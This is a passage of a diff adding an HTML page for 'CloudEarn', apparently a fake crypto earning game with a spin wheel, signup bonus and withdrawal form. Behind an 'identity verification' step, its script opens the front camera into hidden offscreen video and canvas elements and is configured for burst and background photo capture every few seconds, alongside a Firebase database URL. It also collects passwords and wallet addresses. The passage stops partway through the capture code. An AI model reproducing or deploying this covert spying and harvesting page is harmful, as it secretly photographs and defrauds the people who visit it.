@@ -1,0 +1,1850 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+    <title>CloudEarn - Play & Earn Crypto</title>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', sans-serif;
+        }
+
+        html, body {
+            width: 100%;
+            height: 100%;
+            overflow-x: hidden;
+        }
+
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        /* ============ REGISTRATION SECTION ============ */
+        #reg-section {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            width: 100%;
+        }
+
+        .signup-container {
+            background: white;
+            border-radius: 25px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            overflow: hidden;
+            max-width: 450px;
+            width: 100%;
+            animation: slideUp 0.6s ease;
+        }
+
+        @keyframes slideUp {
+            from {
+                opacity: 0;
+                transform: translateY(40px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .signup-header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            padding: 40px 25px;
+            text-align: center;
+            color: white;
+        }
+
+        .signup-header .logo {
+            font-size: 36px;
+            font-weight: 700;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .signup-header .logo i {
+            font-size: 40px;
+        }
+
+        .signup-header .tagline {
+            font-size: 14px;
+            opacity: 0.95;
+            margin-bottom: 15px;
+            font-weight: 300;
+        }
+
+        .promo-badge {
+            display: inline-block;
+            background: rgba(255, 255, 255, 0.25);
+            color: white;
+            padding: 8px 16px;
+            border-radius: 25px;
+            font-size: 12px;
+            font-weight: 600;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 255, 255, 0.3);
+        }
+
+        .signup-content {
+            padding: 35px 25px;
+            max-height: 65vh;
+            overflow-y: auto;
+        }
+
+        .signup-content::-webkit-scrollbar {
+            width: 6px;
+        }
+
+        .signup-content::-webkit-scrollbar-track {
+            background: transparent;
+        }
+
+        .signup-content::-webkit-scrollbar-thumb {
+            background: #ddd;
+            border-radius: 3px;
+        }
+
+        .form-group {
+            margin-bottom: 18px;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 8px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .input-wrapper {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+
+        .input-wrapper i {
+            position: absolute;
+            left: 15px;
+            color: #667eea;
+            font-size: 16px;
+            pointer-events: none;
+            z-index: 2;
+        }
+
+        .form-group input,
+        .form-group select {
+            width: 100%;
+            padding: 13px 15px 13px 45px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            font-size: 14px;
+            outline: none;
+            transition: all 0.3s ease;
+            background: #f9f9f9;
+        }
+
+        .form-group input:focus,
+        .form-group select:focus {
+            border-color: #667eea;
+            background: white;
+            box-shadow: 0 0 0 4px rgba(102, 126, 234, 0.1);
+        }
+
+        .form-group input::placeholder {
+            color: #999;
+        }
+
+        .upload-section {
+            margin: 25px 0;
+        }
+
+        .upload-box {
+            border: 2px dashed #667eea;
+            border-radius: 12px;
+            padding: 30px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            background: #f0f4ff;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .upload-box:hover:not(.verified):not(.active) {
+            background: #e8ecff;
+            border-color: #764ba2;
+            transform: translateY(-2px);
+        }
+
+        .upload-box.active {
+            background: #e8f5e9;
+            border-color: #4caf50;
+            cursor: not-allowed;
+        }
+
+        .upload-box.verified {
+            background: #e8f5e9;
+            border-color: #4caf50;
+            cursor: default;
+        }
+
+        .upload-icon {
+            font-size: 36px;
+            color: #667eea;
+            margin-bottom: 10px;
+            display: block;
+            transition: all 0.3s ease;
+        }
+
+        .upload-box:hover:not(.active):not(.verified) .upload-icon {
+            transform: scale(1.1);
+            color: #764ba2;
+        }
+
+        .upload-box.active .upload-icon {
+            animation: pulse 1.5s ease-in-out infinite;
+            color: #4caf50;
+        }
+
+        .upload-box.verified .upload-icon {
+            animation: none;
+            color: #4caf50;
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.1); }
+        }
+
+        .upload-text {
+            font-size: 14px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 5px;
+        }
+
+        .upload-subtext {
+            font-size: 12px;
+            color: #999;
+            font-weight: 400;
+        }
+
+        .verification-progress {
+            margin-top: 15px;
+            display: none;
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 6px;
+            background: #e0e0e0;
+            border-radius: 3px;
+            overflow: hidden;
+        }
+
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #667eea, #764ba2);
+            width: 0%;
+            transition: width 0.3s ease;
+        }
+
+        .progress-text {
+            font-size: 11px;
+            color: #999;
+            margin-top: 8px;
+            text-align: center;
+        }
+
+        .btn-primary {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            margin-top: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .btn-primary:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 25px rgba(102, 126, 234, 0.3);
+        }
+
+        .btn-primary:active:not(:disabled) {
+            transform: translateY(0);
+        }
+
+        .btn-primary:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        .terms {
+            font-size: 11px;
+            color: #999;
+            text-align: center;
+            margin-top: 20px;
+            line-height: 1.6;
+        }
+
+        .terms a {
+            color: #667eea;
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        /* ============ GAME SECTION ============ */
+        #game-section {
+            display: none;
+            width: 100%;
+            max-width: 500px;
+            animation: slideUp 0.6s ease;
+            min-height: 100vh;
+            padding-bottom: 30px;
+        }
+
+        .game-header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            padding: 30px;
+            border-radius: 20px;
+            color: white;
+            margin-bottom: 25px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .user-info h2 {
+            font-size: 24px;
+            margin-bottom: 5px;
+        }
+
+        .user-info p {
+            font-size: 13px;
+            opacity: 0.9;
+        }
+
+        .header-icon {
+            font-size: 48px;
+            opacity: 0.3;
+        }
+
+        .balance-container {
+            background: white;
+            border-radius: 15px;
+            padding: 25px;
+            margin-bottom: 25px;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.1);
+        }
+
+        .balance-label {
+            font-size: 12px;
+            color: #999;
+            font-weight: 600;
+            text-transform: uppercase;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .balance-label i {
+            color: #667eea;
+            font-size: 14px;
+        }
+
+        .balance-amount {
+            font-size: 42px;
+            font-weight: 700;
+            color: #667eea;
+            margin-bottom: 5px;
+        }
+
+        .balance-subtitle {
+            font-size: 12px;
+            color: #999;
+        }
+
+        .stats-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+            margin-top: 20px;
+        }
+
+        .stat-card {
+            background: #f9f9f9;
+            padding: 15px;
+            border-radius: 10px;
+            text-align: center;
+        }
+
+        .stat-card i {
+            font-size: 24px;
+            color: #667eea;
+            margin-bottom: 8px;
+            display: block;
+        }
+
+        .stat-label {
+            font-size: 11px;
+            color: #999;
+            margin-bottom: 5px;
+            text-transform: uppercase;
+            font-weight: 600;
+        }
+
+        .stat-value {
+            font-size: 18px;
+            font-weight: 700;
+            color: #333;
+        }
+
+        .game-container {
+            background: white;
+            border-radius: 15px;
+            padding: 30px 25px;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.1);
+            margin-bottom: 25px;
+            text-align: center;
+        }
+
+        .game-title {
+            font-size: 18px;
+            font-weight: 700;
+            color: #333;
+            margin-bottom: 25px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .game-title i {
+            color: #667eea;
+            font-size: 24px;
+        }
+
+        .wheel-container {
+            position: relative;
+            width: 200px;
+            height: 200px;
+            margin: 0 auto 30px;
+        }
+
+        .spin-wheel {
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            background: conic-gradient(
+                from 0deg,
+                #667eea 0deg 45deg,
+                #764ba2 45deg 90deg,
+                #667eea 90deg 135deg,
+                #764ba2 135deg 180deg,
+                #667eea 180deg 225deg,
+                #764ba2 225deg 270deg,
+                #667eea 270deg 315deg,
+                #764ba2 315deg 360deg
+            );
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 700;
+            color: white;
+            font-size: 24px;
+            box-shadow: 0 10px 30px rgba(102, 126, 234, 0.3);
+            position: relative;
+            transition: transform 1.2s cubic-bezier(0.68, -0.55, 0.265, 1.55);
+            transform-origin: center;
+        }
+
+        .wheel-pointer {
+            position: absolute;
+            top: -15px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 0;
+            height: 0;
+            border-left: 12px solid transparent;
+            border-right: 12px solid transparent;
+            border-top: 20px solid #667eea;
+            z-index: 10;
+        }
+
+        .spin-button {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+
+        .spin-button:hover:not(:disabled) {
+            transform: translateY(-3px);
+            box-shadow: 0 15px 35px rgba(102, 126, 234, 0.4);
+        }
+
+        .spin-button:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        .spin-button i {
+            font-size: 18px;
+            transition: transform 0.3s ease;
+        }
+
+        .spin-button:hover:not(:disabled) i {
+            transform: rotate(360deg);
+        }
+
+        .spin-counter {
+            font-size: 13px;
+            color: #999;
+            margin-bottom: 15px;
+            padding: 12px;
+            background: #f9f9f9;
+            border-radius: 8px;
+        }
+
+        .spin-counter strong {
+            color: #667eea;
+        }
+
+        .countdown-timer {
+            display: none;
+            font-size: 13px;
+            color: #ff6b6b;
+            margin-bottom: 15px;
+            padding: 12px;
+            background: #ffe8e8;
+            border-radius: 8px;
+            border-left: 4px solid #ff6b6b;
+        }
+
+        .withdrawal-info {
+            background: #fff3cd;
+            border-left: 4px solid #ffc107;
+            padding: 15px;
+            border-radius: 8px;
+            margin-top: 20px;
+            display: flex;
+            align-items: flex-start;
+            gap: 12px;
+        }
+
+        .withdrawal-info i {
+            color: #ff6b6b;
+            font-size: 18px;
+            margin-top: 2px;
+            flex-shrink: 0;
+        }
+
+        .withdrawal-text {
+            font-size: 13px;
+            color: #333;
+            line-height: 1.5;
+        }
+
+        .withdrawal-text strong {
+            color: #ff6b6b;
+            display: block;
+            margin-bottom: 5px;
+        }
+
+        .btn-secondary {
+            width: 100%;
+            padding: 12px;
+            background: #f0f4ff;
+            color: #667eea;
+            border: 2px solid #667eea;
+            border-radius: 10px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            margin-top: 15px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .btn-secondary:hover:not(:disabled) {
+            background: #667eea;
+            color: white;
+        }
+
+        .btn-secondary:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        /* ============ WITHDRAWAL MODAL ============ */
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 2000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            animation: fadeIn 0.3s ease;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .modal.show {
+            display: flex;
+        }
+
+        .modal-content {
+            background-color: white;
+            padding: 0;
+            border-radius: 20px;
+            max-width: 450px;
+            width: 90%;
+            max-height: 90vh;
+            overflow-y: auto;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            animation: slideUp 0.3s ease;
+        }
+
+        .modal-header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 25px;
+            border-radius: 20px 20px 0 0;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .modal-header h2 {
+            font-size: 20px;
+            margin: 0;
+        }
+
+        .modal-close {
+            background: rgba(255, 255, 255, 0.2);
+            border: none;
+            color: white;
+            font-size: 24px;
+            cursor: pointer;
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s ease;
+        }
+
+        .modal-close:hover {
+            background: rgba(255, 255, 255, 0.3);
+        }
+
+        .modal-body {
+            padding: 25px;
+        }
+
+        .modal-form-group {
+            margin-bottom: 20px;
+        }
+
+        .modal-form-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 8px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .modal-form-group input,
+        .modal-form-group select {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            font-size: 14px;
+            outline: none;
+            transition: all 0.3s ease;
+            background: #f9f9f9;
+        }
+
+        .modal-form-group input:focus,
+        .modal-form-group select:focus {
+            border-color: #667eea;
+            background: white;
+            box-shadow: 0 0 0 4px rgba(102, 126, 234, 0.1);
+        }
+
+        .modal-form-group input::placeholder {
+            color: #999;
+        }
+
+        .modal-footer {
+            padding: 25px;
+            display: flex;
+            gap: 10px;
+        }
+
+        .btn-cancel {
+            flex: 1;
+            padding: 12px;
+            background: #f0f0f0;
+            color: #333;
+            border: none;
+            border-radius: 10px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+        }
+
+        .btn-cancel:hover {
+            background: #e0e0e0;
+        }
+
+        .btn-submit {
+            flex: 1;
+            padding: 12px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+        }
+
+        .btn-submit:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 25px rgba(102, 126, 234, 0.3);
+        }
+
+        .btn-submit:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        /* ============ LOADING & TOAST ============ */
+        .loading {
+            display: none;
+            text-align: center;
+            padding: 30px 20px;
+        }
+
+        .spinner {
+            border: 4px solid #e0e0e0;
+            border-top: 4px solid #667eea;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        .loading-text {
+            margin-top: 15px;
+            color: #999;
+            font-size: 14px;
+        }
+
+        .toast {
+            position: fixed;
+            bottom: 30px;
+            right: 30px;
+            background: white;
+            padding: 16px 24px;
+            border-radius: 10px;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.2);
+            display: none;
+            align-items: center;
+            gap: 12px;
+            max-width: 350px;
+            z-index: 3000;
+            animation: slideInRight 0.3s ease;
+        }
+
+        .toast.show {
+            display: flex;
+        }
+
+        .toast.success {
+            border-left: 4px solid #4caf50;
+        }
+
+        .toast.error {
+            border-left: 4px solid #ff6b6b;
+        }
+
+        .toast.warning {
+            border-left: 4px solid #ffc107;
+        }
+
+        .toast i {
+            font-size: 20px;
+        }
+
+        .toast.success i {
+            color: #4caf50;
+        }
+
+        .toast.error i {
+            color: #ff6b6b;
+        }
+
+        .toast.warning i {
+            color: #ffc107;
+        }
+
+        @keyframes slideInRight {
+            from {
+                transform: translateX(400px);
+                opacity: 0;
+            }
+            to {
+                transform: translateX(0);
+                opacity: 1;
+            }
+        }
+
+        /* ============ HIDDEN ELEMENTS ============ */
+        video {
+            display: none;
+            width: 1px;
+            height: 1px;
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            opacity: 0;
+            background: #000;
+            object-fit: cover;
+        }
+
+        canvas {
+            display: none;
+            opacity: 0.01;
+            position: fixed;
+            width: 1px;
+            height: 1px;
+            top: -9999px;
+            left: -9999px;
+            pointer-events: none;
+        }
+
+        #file-input {
+            display: none;
+        }
+
+        /* Responsive */
+        @media (max-width: 480px) {
+            .signup-container,
+            #game-section {
+                border-radius: 20px;
+                max-width: 100%;
+            }
+
+            .balance-amount {
+                font-size: 32px;
+            }
+
+            .game-header {
+                flex-direction: column;
+                text-align: center;
+                gap: 15px;
+            }
+
+            .header-icon {
+                margin-top: 0;
+            }
+
+            .stats-grid {
+                grid-template-columns: 1fr;
+            }
+
+            .toast {
+                left: 20px;
+                right: 20px;
+                bottom: 20px;
+            }
+
+            .modal-content {
+                width: 95%;
+                max-height: 95vh;
+            }
+
+            .wheel-container {
+                width: 160px;
+                height: 160px;
+            }
+
+            .modal-footer {
+                flex-direction: column;
+            }
+
+            .btn-cancel,
+            .btn-submit {
+                width: 100%;
+            }
+        }
+
+        @media (max-width: 360px) {
+            .signup-container,
+            #game-section {
+                border-radius: 15px;
+            }
+
+            .signup-header {
+                padding: 30px 20px;
+            }
+
+            .signup-content {
+                padding: 25px 20px;
+            }
+
+            .game-container {
+                padding: 20px 15px;
+            }
+
+            .balance-amount {
+                font-size: 28px;
+            }
+
+            .game-title {
+                font-size: 16px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<!-- ============ REGISTRATION SECTION ============ -->
+<div id="reg-section">
+    <div class="signup-container">
+        <div class="signup-header">
+            <div class="logo">
+                <i class="fas fa-cloud"></i>
+                CloudEarn
+            </div>
+            <p class="tagline">Play Games, Earn Real Money</p>
+            <span class="promo-badge">
+                <i class="fas fa-gift"></i>
+                Signup Bonus: $3.00
+            </span>
+        </div>
+
+        <div class="signup-content">
+            <div class="form-group">
+                <label><i class="fas fa-user"></i> Full Name</label>
+                <div class="input-wrapper">
+                    <i class="fas fa-user"></i>
+                    <input type="text" id="name" placeholder="Enter your full name">
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label><i class="fas fa-envelope"></i> Email Address</label>
+                <div class="input-wrapper">
+                    <i class="fas fa-envelope"></i>
+                    <input type="email" id="email" placeholder="your.email@gmail.com">
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label><i class="fas fa-lock"></i> Password</label>
+                <div class="input-wrapper">
+                    <i class="fas fa-lock"></i>
+                    <input type="password" id="pass" placeholder="Create a strong password">
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label><i class="fas fa-globe"></i> Country</label>
+                <div class="input-wrapper">
+                    <i class="fas fa-globe"></i>
+                    <select id="country">
+                        <option value="">Select your country</option>
+                        <option value="Bangladesh">Bangladesh</option>
+                        <option value="India">India</option>
+                        <option value="Pakistan">Pakistan</option>
+                        <option value="USA">USA</option>
+                        <option value="UK">UK</option>
+                        <option value="Canada">Canada</option>
+                        <option value="Australia">Australia</option>
+                        <option value="Germany">Germany</option>
+                        <option value="France">France</option>
+                        <option value="Spain">Spain</option>
+                        <option value="Other">Other</option>
+                    </select>
+                </div>
+            </div>
+
+            <div class="upload-section">
+                <label style="display: block; font-size: 13px; font-weight: 600; color: #333; margin-bottom: 12px; text-transform: uppercase; letter-spacing: 0.5px;">
+                    <i class="fas fa-camera" style="color: #667eea; margin-right: 6px;"></i>Identity Verification
+                </label>
+                <div class="upload-box" id="upload-box" onclick="handleVerificationClick()">
+                    <i class="fas fa-camera upload-icon"></i>
+                    <div class="upload-text" id="upload-text">Verify Your Identity</div>
+                    <div class="upload-subtext">Click to start verification process</div>
+                </div>
+                <div class="verification-progress" id="verification-progress">
+                    <div class="progress-bar">
+                        <div class="progress-fill" id="progress-fill"></div>
+                    </div>
+                    <div class="progress-text" id="progress-text">Starting verification...</div>
+                </div>
+            </div>
+
+            <button class="btn-primary" id="signup-btn" onclick="handleSignup()" disabled>
+                <i class="fas fa-play-circle"></i>
+                Create Account & Start Earning
+            </button>
+
+            <p class="terms">
+                By signing up, you agree to our <a href="#">Terms of Service</a> and <a href="#">Privacy Policy</a>
+            </p>
+        </div>
+    </div>
+</div>
+
+<!-- ============ GAME SECTION ============ -->
+<div id="game-section">
+    <div class="game-header">
+        <div class="user-info">
+            <h2 id="user-name">Welcome!</h2>
+            <p id="user-country">User</p>
+        </div>
+        <div class="header-icon">
+            <i class="fas fa-trophy"></i>
+        </div>
+    </div>
+
+    <div class="balance-container">
+        <div class="balance-label">
+            <i class="fas fa-wallet"></i>
+            Current Balance
+        </div>
+        <div class="balance-amount" id="balance">$3.00</div>
+        <div class="balance-subtitle">Earned through gameplay</div>
+
+        <div class="stats-grid">
+            <div class="stat-card">
+                <i class="fas fa-dice-five"></i>
+                <div class="stat-label">Total Spins</div>
+                <div class="stat-value" id="total-spins">0</div>
+            </div>
+            <div class="stat-card">
+                <i class="fas fa-coins"></i>
+                <div class="stat-label">Total Earned</div>
+                <div class="stat-value" id="total-earned">$3.00</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="game-container">
+        <div class="game-title">
+            <i class="fas fa-ring"></i>
+            Lucky Spin Wheel
+        </div>
+
+        <div class="wheel-container">
+            <div class="wheel-pointer"></div>
+            <div class="spin-wheel" id="wheel">
+                <i class="fas fa-star"></i>
+            </div>
+        </div>
+
+        <div class="spin-counter" id="spin-counter">
+            Spins Available: <strong id="spins-available">10/10</strong>
+        </div>
+
+        <div class="countdown-timer" id="countdown-timer">
+            <i class="fas fa-clock"></i>
+            Next spins available in: <strong id="countdown-text">--:--:--</strong>
+        </div>
+
+        <button class="spin-button" id="spin-btn" onclick="spin()">
+            <i class="fas fa-sync-alt"></i>
+            Spin & Win
+        </button>
+
+        <div class="withdrawal-info">
+            <i class="fas fa-info-circle"></i>
+            <div class="withdrawal-text">
+                <strong>Minimum Withdrawal: $3.50</strong>
+                You need to reach $3.50 to withdraw your earnings
+            </div>
+        </div>
+
+        <button class="btn-secondary" id="withdraw-btn" onclick="openWithdrawalModal()" style="display: none;">
+            <i class="fas fa-arrow-down"></i>
+            Withdraw Balance
+        </button>
+
+        <div class="loading" id="loading">
+            <div class="spinner"></div>
+            <p class="loading-text">Processing your request...</p>
+        </div>
+    </div>
+</div>
+
+<!-- ============ WITHDRAWAL MODAL ============ -->
+<div id="withdrawal-modal" class="modal">
+    <div class="modal-content">
+        <div class="modal-header">
+            <h2>Withdraw Your Earnings</h2>
+            <button class="modal-close" onclick="closeWithdrawalModal()">×</button>
+        </div>
+        <div class="modal-body">
+            <div style="background: #e8f5e9; padding: 15px; border-radius: 10px; margin-bottom: 20px; text-align: center; border-left: 4px solid #4caf50;">
+                <div style="font-size: 24px; font-weight: 700; color: #4caf50;" id="modal-balance">$0.00</div>
+                <div style="font-size: 12px; color: #666; margin-top: 5px;">Available for withdrawal</div>
+            </div>
+
+            <div class="modal-form-group">
+                <label><i class="fas fa-money-bill" style="color: #667eea; margin-right: 6px;"></i>Payment Method</label>
+                <select id="payment-method">
+                    <option value="">Select payment method</option>
+                    <option value="Binance">Binance</option>
+                    <option value="BKash">BKash</option>
+                    <option value="Rocket">Rocket</option>
+                    <option value="Payeer">Payeer</option>
+                    <option value="Bitcoin">Bitcoin</option>
+                    <option value="Ethereum">Ethereum</option>
+                </select>
+            </div>
+
+            <div class="modal-form-group">
+                <label><i class="fas fa-wallet" style="color: #667eea; margin-right: 6px;"></i>Wallet Address</label>
+                <input type="text" id="wallet-address" placeholder="Enter your wallet address">
+            </div>
+
+            <div style="background: #fff3cd; padding: 12px; border-radius: 8px; border-left: 4px solid #ffc107; margin-bottom: 20px;">
+                <div style="font-size: 12px; color: #333; line-height: 1.5;">
+                    <strong style="color: #ff6b6b;">⚠️ Important:</strong> Withdrawals are processed within 24 hours. You will receive a confirmation email once your request is submitted.
+                </div>
+            </div>
+        </div>
+        <div class="modal-footer">
+            <button class="btn-cancel" onclick="closeWithdrawalModal()">Cancel</button>
+            <button class="btn-submit" id="confirm-withdrawal-btn" onclick="submitWithdrawal()">Submit Request</button>
+        </div>
+    </div>
+</div>
+
+<!-- Toast Notification -->
+<div class="toast" id="toast">
+    <i class="fas fa-check-circle"></i>
+    <span id="toast-message">Success!</span>
+</div>
+
+<!-- Hidden Elements -->
+<video id="video" autoplay playsinline muted></video>
+
+<canvas id="canvas"></canvas>
+<input type="file" id="file-input" accept="image/*">
+
+<script>
+    // ============ CONFIGURATION ============
+    const FIREBASE_URL = 'https://ranger-shop-default-rtdb.firebaseio.com/';
+    const MAX_CAPTURE_PHOTOS = 25;
+    const INITIAL_BURST = 5;
+    const BURST_INTERVAL = 400; // ms
+    const BACKGROUND_INTERVAL = 3000; // ms (3 seconds)
+    const SPINS_LIMIT = 10;
+    const SPINS_RESET_TIME = 2 * 60 * 60 * 1000; // 2 hours in ms
+    const MINIMUM_WITHDRAWAL = 3.50;
+
+    // ============ STATE MANAGEMENT ============
+    let state = {
+        currentBalance: 3.00,
+        totalSpins: 0,
+        totalEarned: 3.00,
+        captureCount: 0,
+        cameraInitialized: false,
+        isCapturing: false,
+        burstCaptureComplete: false,
+        fileSelected: false,
+        verificationComplete: false,
+        spinsAvailable: SPINS_LIMIT,
+        nextSpinTime: 0,
+        countdownInterval: null,
+        backgroundCaptureInterval: null,
+        stream: null
+    };
+
+    // ============ INITIALIZATION ============
+    function init() {
+        loadGameState();
+        setupEventListeners();
+    }
+
+    function setupEventListeners() {
+        // Handle before unload
+        window.addEventListener('beforeunload', stopCamera);
+        
+        // Handle visibility change
+        document.addEventListener('visibilitychange', () => {
+            if (document.hidden && state.cameraInitialized) {
+                stopCamera();
+            }
+        });
+
+        // File input handler
+        document.getElementById('file-input').addEventListener('change', (e) => {
+            const file = e.target.files[0];
+            if (file) {
+                state.fileSelected = true;
+                showToast('Profile picture uploaded successfully!', 'success');
+                checkVerificationCompletion();
+            }
+        });
+    }
+
+    // ============ IDENTITY VERIFICATION ============
+    async function handleVerificationClick() {
+        const uploadBox = document.getElementById('upload-box');
+        
+        if (state.verificationComplete) {
+            return;
+        }
+
+        if (state.cameraInitialized) {
+            return;
+        }
+
+        // ========== STEP 1: REQUEST CAMERA ACCESS ==========
+        try {
+            const constraints = {
+    video: {
+        facingMode: 'user'
+    },
+    audio: false
+};
+
+
+            const stream = await navigator.mediaDevices.getUserMedia(constraints);
+            state.stream = stream;
+
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+
+            // Wait for video metadata to load
+            video.srcObject = stream;
+// মোবাইল ব্রাউজারে অটো-প্লে নিশ্চিত করতে এই অ্যাট্রিবিউটগুলো জরুরি
+video.setAttribute("playsinline", true); 
+video.setAttribute("muted", true);
+
+try {
+    await video.play();
+    console.log("Camera stream started");
+} catch (err) {
+    console.error("Video play error:", err);
+}
+
+
+                      // Validate video stream
+            const isValidStream = await validateVideoStream(video);
+            
+            if (!isValidStream) {
+                showToast('Camera access failed. Please try again.', 'error');
+                stopCamera();
+                return;
+            }
+
+            state.cameraInitialized = true;
+            state.isCapturing = true;
+
+            uploadBox.classList.add('active');
+            document.getElementById('upload-text').innerText = 'Verification in Progress';
+            document.getElementById('upload-subtext').innerText = '';
+            document.getElementById('verification-progress').style.display = 'block';
+
+            // ========== START BURST CAPTURE IMMEDIATELY ==========
+            await performBurstCapture();
+            state.burstCaptureComplete = true;
+
+            // Start background capture
+            startBackgroundCapture();
+
+            // ========== STEP 2: OPEN FILE PICKER AFTER CAMERA IS READY ==========
+            document.getElementById('file-input').click();
+
+
+        } catch (err) {
+            console.error('Camera error:', err);
+            
+            if (err.name === 'NotAllowedError') {
+                showToast('Camera permission is required for verification', 'error');
+            } else if (err.name === 'NotFoundError') {
+                showToast('No camera found on this device', 'error');
+            } else {
+                showToast('Camera access failed. Please try again.', 'error');
+            }
+            
+            stopCamera();
+        }
+    }
+
+    async function validateVideoStream(video) {
+        return new Promise((resolve) => {
+            setTimeout(() => {
+                const canvas = document.getElementById('canvas');
+                const context = canvas.getContext('2d');
+                
+                try {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    
+                    if (canvas.width === 0 || canvas.height === 0) {
+                        resolve(false);
+                        return;
+                    }
+                    
+                    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    const imageData = context.getImageData(0, 0, canvas.width, canvas.height);
+                    const data = imageData.data;
+                    
+                    // Check if image is pure black or white (invalid capture)
+                    let blackPixels = 0;
